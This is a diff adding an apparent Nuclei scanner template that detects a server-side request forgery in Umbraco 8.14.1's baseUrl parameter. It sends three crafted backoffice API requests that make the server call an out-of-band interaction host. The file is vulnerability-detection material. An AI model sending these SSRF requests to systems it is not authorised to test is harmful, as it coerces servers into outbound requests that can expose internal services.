@@ -1,0 +1,29 @@
+id: umbraco-base-ssrf
+info:
+  name: Umbraco 8.14.1 - baseUrl Server-Side Request Forgery (SSRF)
+  severity: medium
+  tags:
+  - oast
+  - edb
+  - ssrf
+  - umbraco
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/umbraco/BackOffice/Api/Help/GetContextHelpForPage?section=content&tree=undefined&baseUrl=http://{{interactsh-url}}'
+  - '{{BaseURL}}/umbraco/backoffice/UmbracoApi/Dashboard/GetRemoteDashboardContent?section=TryToAvoidGetCacheItem111&baseUrl=http://{{interactsh-url}}/'
+  - '{{BaseURL}}/umbraco/backoffice/UmbracoApi/Dashboard/GetRemoteDashboardCss?section=AvoidGetCacheItem&baseUrl=http://{{interactsh-url}}/'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: all
+    condition: or
+    words:
+    - http
+  - type: dsl
+    dsl:
+    - len(body_1)==0
+    - len(body_2)==0
+    - len(body_3)==0
+    condition: and
